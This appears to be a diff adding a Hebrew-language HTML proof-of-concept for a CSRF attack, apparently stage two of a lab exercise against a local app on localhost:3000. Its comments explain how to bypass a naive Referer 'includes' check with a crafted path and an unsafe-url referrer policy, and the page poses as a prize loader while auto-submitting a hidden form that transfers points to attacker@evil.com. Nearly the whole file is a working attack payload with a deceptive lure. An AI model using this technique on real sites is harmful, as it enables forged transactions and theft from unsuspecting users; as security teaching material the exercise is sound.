@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <!--
+    עקיפת ההגנה החלקית (שלב ב' של CSRF):
+    1) הדף מוגש מנתיב שמכיל את המחרוזת "localhost:3000"
+       (למשל http://localhost:4000/go/localhost:3000/csrf.html).
+    2) meta referrer=unsafe-url מכריח את הדפדפן לשלוח את ה-URL המלא
+       כ-Referer גם בבקשה חוצת-מקור.
+    כך ה-Referer מכיל "localhost:3000" ובדיקת ה-includes הנאיבית עוברת,
+    למרות שהבקשה מגיעה מהתוקף.
+  -->
+  <meta name="referrer" content="unsafe-url">
+  <title>טוען את הפרס שלך...</title>
+  <style>body { font-family: system-ui, sans-serif; max-width: 720px; margin: 40px auto; padding: 0 20px; }</style>
+</head>
+<body>
+  <h1>🎁 עוד רגע והפרס אצלך...</h1>
+  <p>אל תסגרי את החלון. טוען...</p>
+
+  <form id="attack" action="http://localhost:3000/api/points/transfer" method="POST">
+    <input type="hidden" name="recipientEmail" value="attacker@evil.com">
+    <input type="hidden" name="amount" value="100">
+  </form>
+
+  <script>
+    const params = new URLSearchParams(location.search);
+    const to = params.get("to");
+    if (to) document.querySelector("[name=recipientEmail]").value = to;
+    document.getElementById("attack").submit();
+  </script>
+</body>
+</html>
